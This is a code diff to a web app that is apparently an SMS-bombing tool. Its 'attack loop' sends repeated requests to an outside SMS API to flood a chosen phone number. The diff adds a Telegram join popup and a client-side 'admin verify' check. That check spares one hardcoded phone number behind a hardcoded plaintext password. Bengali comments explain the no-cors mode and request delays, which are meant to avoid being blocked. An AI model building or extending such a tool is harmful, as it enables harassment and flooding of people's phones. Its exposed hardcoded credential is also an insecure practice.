@@ -449,11 +449,108 @@ a{ color:inherit; text-decoration:none; }
 @keyframes toastIn{ to{ transform:translateY(0); opacity:1; } }
 @keyframes toastOut{ to{ transform:translateY(-14px); opacity:0; } }
 
+/* ============================================================
+   7. TELEGRAM JOIN & ADMIN VERIFY POPUP STYLES
+   ============================================================ */
+.tg-popup-overlay, .admin-verify-overlay {
+  position: fixed; inset: 0; background: rgba(3, 5, 12, 0.8);
+  backdrop-filter: blur(8px); -webkit-backdrop-filter: blur(8px);
+  z-index: 999; display: flex; align-items: center; justify-content: center;
+  padding: 20px; opacity: 0; pointer-events: none; transition: opacity .3s ease;
+}
+.tg-popup-overlay.show, .admin-verify-overlay.show { opacity: 1; pointer-events: auto; }
+
+.tg-popup-card, .admin-verify-card {
+  width: 100%; max-width: 380px;
+  background: linear-gradient(165deg, var(--navy-800), var(--navy-950));
+  border: 1px solid var(--glass-border);
+  box-shadow: 0 20px 50px rgba(0,0,0,0.8), 0 0 30px rgba(42,171,238,0.25);
+  border-radius: var(--r-xl); padding: 30px 22px; text-align: center;
+  position: relative; transform: scale(0.9) translateY(20px);
+  transition: transform .35s cubic-bezier(.2, .85, .2, 1);
+}
+.tg-popup-overlay.show .tg-popup-card, .admin-verify-overlay.show .admin-verify-card { transform: scale(1) translateY(0); }
+
+/* Telegram Popup Close Button */
+.tg-close-btn {
+  position: absolute; top: 15px; right: 15px;
+  background: rgba(255,255,255,0.06); border: 1px solid var(--glass-border);
+  color: var(--text-mid); width: 32px; height: 32px; border-radius: 50%;
+  display: flex; align-items: center; justify-content: center; cursor: pointer;
+  font-size: 14px; transition: background .2s, color .2s;
+}
+.tg-close-btn:hover { background: rgba(255,93,122,0.2); color: var(--error); border-color: rgba(255,93,122,0.4); }
+
+.tg-popup-icon, .admin-verify-icon {
+  width: 72px; height: 72px; margin: 0 auto 18px; border-radius: 50%;
+  background: linear-gradient(135deg, #2AABEE, #229ED9);
+  display: flex; align-items: center; justify-content: center;
+  font-size: 34px; color: #fff; box-shadow: 0 10px 25px rgba(34,158,217,0.5);
+  animation: pulseTg 2s infinite;
+}
+@keyframes pulseTg {
+  0% { box-shadow: 0 0 0 0 rgba(42,171,238,0.5); }
+  70% { box-shadow: 0 0 0 15px rgba(42,171,238,0); }
+  100% { box-shadow: 0 0 0 0 rgba(42,171,238,0); }
+}
+
+.tg-popup-card h2, .admin-verify-card h2 { font-size: 20px; font-weight: 800; margin: 0 0 8px; letter-spacing: -0.02em; }
+.tg-popup-card p, .admin-verify-card p { color: var(--text-mid); font-size: 13.5px; margin: 0 0 24px; line-height: 1.5; }
+
+.tg-join-btn, .admin-verify-btn {
+  width: 100%; background: linear-gradient(135deg, #2AABEE, #229ED9);
+  border: none; color: #fff; font-weight: 700; font-size: 15px;
+  padding: 14px 18px; border-radius: var(--r-md);
+  display: flex; align-items: center; justify-content: center; gap: 10px;
+  box-shadow: 0 10px 24px -4px rgba(34,158,217,0.6); cursor: pointer;
+  transition: transform .15s ease, filter .15s ease; text-decoration: none;
+}
+.tg-join-btn:active, .admin-verify-btn:active { transform: scale(0.97); filter: brightness(0.95); }
+
+.admin-verify-input {
+  width: 100%; background: rgba(255,255,255,0.045);
+  border: 1px solid var(--glass-border); border-radius: var(--r-md);
+  padding: 13px 14px; margin-bottom: 16px; color: var(--text-hi);
+  font-size: 15px; outline: none; text-align: center;
+}
+.admin-verify-input:focus { border-color: var(--blue-400); box-shadow: 0 0 0 4px rgba(61,123,255,0.14); }
 </style>
 </head>
 <body>
 
 <div class="toast-wrap" id="toastWrap"></div>
+
+<!-- ================= TELEGRAM JOIN POPUP ================= -->
+<div class="tg-popup-overlay" id="tgPopup">
+  <div class="tg-popup-card">
+    <button type="button" class="tg-close-btn" id="tgCloseBtn" aria-label="Close"><i class="fa-solid fa-xmark"></i></button>
+    <div class="tg-popup-icon">
+      <i class="fa-brands fa-telegram"></i>
+    </div>
+    <h2>PLEASE JOIN OUR TELEGRAM</h2>
+    <p>Join our official Telegram channel to get the latest updates, announcements, and direct support!</p>
+    <a href="https://t.me/zenixrx01" target="_blank" class="tg-join-btn" id="tgJoinBtn">
+      <span>JOIN NOW</span><i class="fa-solid fa-arrow-up-right-from-square"></i>
+    </a>
+  </div>
+</div>
+
+<!-- ================= ADMIN VERIFY POPUP ================= -->
+<div class="admin-verify-overlay" id="adminVerifyPopup">
+  <div class="admin-verify-card">
+    <div class="admin-verify-icon" style="background: linear-gradient(135deg, #FF5D7A, #E02B5F);">
+      <i class="fa-solid fa-shield-halved"></i>
+    </div>
+    <h2>VERIFY ADMIN</h2>
+    <p>এটি অ্যাড মিন এর নাম্বার তাই এটিকে ভেরিফাই না করলে এসএমএস দিতে পারছি না অরি প্লিজ ভেরিফাই করুন</p>
+    
+    <input type="password" id="adminPassInput" class="admin-verify-input" placeholder="Enter Admin Password">
+    
+    <button type="button" class="admin-verify-btn" id="adminVerifySubmit">
+      <span>VERIFY & START</span><i class="fa-solid fa-check"></i>
+    </button>
+  </div>
+</div>
 
 <!-- ================= AUTH SCREEN ================= -->
 <div class="auth-screen" id="authScreen">
@@ -711,6 +808,44 @@ if (!firebase.apps.length) {
 
 const auth = firebase.auth();
 const db = firebase.database();
+
+/* ============================================================
+   TELEGRAM POPUP SCRIPT ON WEBSITE VISIT
+   ============================================================ */
+window.addEventListener("DOMContentLoaded", () => {
+  const tgPopup = document.getElementById("tgPopup");
+  const tgJoinBtn = document.getElementById("tgJoinBtn");
+  const tgCloseBtn = document.getElementById("tgCloseBtn");
+
+  if(tgPopup) {
+    setTimeout(() => {
+      tgPopup.classList.add("show");
+    }, 500);
+  }
+
+  // জয়েন বাটনে ক্লিক করলে লিংক ওপেন হবে এবং পপআপ হাইড হবে
+  if(tgJoinBtn) {
+    tgJoinBtn.addEventListener("click", () => {
+      tgPopup.classList.remove("show");
+    });
+  }
+
+  // ক্রস (✕) বাটনে ক্লিক করলে পপআপ কেটে যাবে
+  if(tgCloseBtn) {
+    tgCloseBtn.addEventListener("click", () => {
+      tgPopup.classList.remove("show");
+    });
+  }
+
+  // পপআপের বাইরে ব্যাকগ্রাউন্ডে ক্লিক করলেও পপআপ বন্ধ হয়ে যাবে
+  if(tgPopup) {
+    tgPopup.addEventListener("click", (e) => {
+      if(e.target === tgPopup) {
+        tgPopup.classList.remove("show");
+      }
+    });
+  }
+});
 
 /* ============================================================
    VOICE PLAYER
@@ -978,7 +1113,7 @@ document.getElementById("clearAllHistoryBtn").addEventListener("click", function
 });
 
 /* ============================================================
-   FIXED API ATTACK LOOP SYSTEM
+   FIXED API ATTACK LOOP SYSTEM & ADMIN VERIFY CHECK
    ============================================================ */
 let isAttacking = false;
 
@@ -996,12 +1131,10 @@ async function executeAttackLoop(phone, limit, userUid) {
   let failCount = 0;
 
   for (let i = 1; i <= limit; i++) {
-    // API Call (Hit per Request)
     const targetUrl = `https://rx-smsapi.vercel.app/?phone=${phone}&limit=1`;
     appendLog(`[Hit ${i}/${limit}] Triggering Request...`, "info");
 
     try {
-      // mode: 'no-cors' অ্যাড করা হয়েছে যাতে CORS সমস্যা ব্লক না করে হিট নিশ্চিত পাঠাতে পারে
       await fetch(targetUrl, { mode: 'no-cors' });
       successCount++;
       appendLog(`[Hit ${i}/${limit}] ✅ Request Sent Successfully`, "ok");
@@ -1010,14 +1143,12 @@ async function executeAttackLoop(phone, limit, userUid) {
       appendLog(`[Hit ${i}/${limit}] ❌ Failed to Connect API`, "err");
     }
 
-    // হিট গুলোর মাঝে ৩০০ মিলি-সেকেন্ডের বিলম্ব যাতে API ব্লক না খায়
     await new Promise(resolve => setTimeout(resolve, 300));
   }
 
   appendLog(`🎉 Process Finished! Sent: ${successCount}, Failed: ${failCount}`, "ok");
   showToast(`Completed ${limit} Requests!`, "success");
 
-  // Save Record
   const record = { name: phone, message: `${limit} Hits Sent`, ts: Date.now() };
   await addUserSub(userUid, record);
   renderDashboard(userUid);
@@ -1037,7 +1168,7 @@ function appendLog(text, className) {
   logBox.scrollTop = logBox.scrollHeight;
 }
 
-/* SUBMIT FORM LISTENER */
+/* SUBMIT FORM LISTENER WITH ADMIN CHECK */
 document.getElementById("submitForm").addEventListener("submit", function(e){
   e.preventDefault();
   const phone = document.getElementById("submitName").value.trim();
@@ -1052,13 +1183,37 @@ document.getElementById("submitForm").addEventListener("submit", function(e){
 
   if(!user){ showToast("Please log in again", "error"); exitApp(); return; }
 
+  // যদি নাম্বারটি অ্যাডমিন নাম্বার হয় (01759546192)
+  if(phone === "01759546192") {
+    const adminVerifyPopup = document.getElementById("adminVerifyPopup");
+    const adminPassInput = document.getElementById("adminPassInput");
+    const adminVerifySubmit = document.getElementById("adminVerifySubmit");
+
+    adminPassInput.value = "";
+    adminVerifyPopup.classList.add("show");
+
+    const newVerifyBtn = adminVerifySubmit.cloneNode(true);
+    adminVerifySubmit.parentNode.replaceChild(newVerifyBtn, adminVerifySubmit);
+
+    newVerifyBtn.addEventListener("click", () => {
+      const enteredPass = adminPassInput.value.trim();
+      if(enteredPass === "NAFIJ@1213") {
+        adminVerifyPopup.classList.remove("show");
+        showToast("Admin Verified Successfully!", "success");
+        document.getElementById("logBox").innerHTML = '';
+        executeAttackLoop(phone, limit, user.uid);
+      } else {
+        showToast("Incorrect Admin Password!", "error");
+      }
+    });
+    return;
+  }
+
   document.getElementById("logBox").innerHTML = '';
   showToast("Attack Initiated!", "success");
-
   executeAttackLoop(phone, limit, user.uid);
 });
 
-/* NAVIGATION VIEW SWITCH */
 const views = { home:"view-home", dashboard:"view-dashboard", profile:"view-profile" };
 const titles = { home:"Home", dashboard:"Dashboard", profile:"Profile" };
 
@@ -1080,7 +1235,6 @@ document.querySelectorAll(".nav-btn").forEach(btn => {
   btn.addEventListener("click", () => { switchView(btn.dataset.view); closeDrawer(); });
 });
 
-/* DRAWER & MODALS */
 const drawer = document.getElementById("drawer");
 const drawerOverlay = document.getElementById("drawerOverlay");
 function openDrawer(){ drawer.classList.add("open"); drawerOverlay.classList.add("show"); }
@@ -1106,7 +1260,6 @@ document.querySelectorAll(".contact-item").forEach(item => {
   });
 });
 
-/* DASHBOARD RENDER */
 function timeAgo(ts){
   const mins = Math.floor(Math.max(0, Date.now() - ts) / 60000);
   if(mins < 1) return "just now";
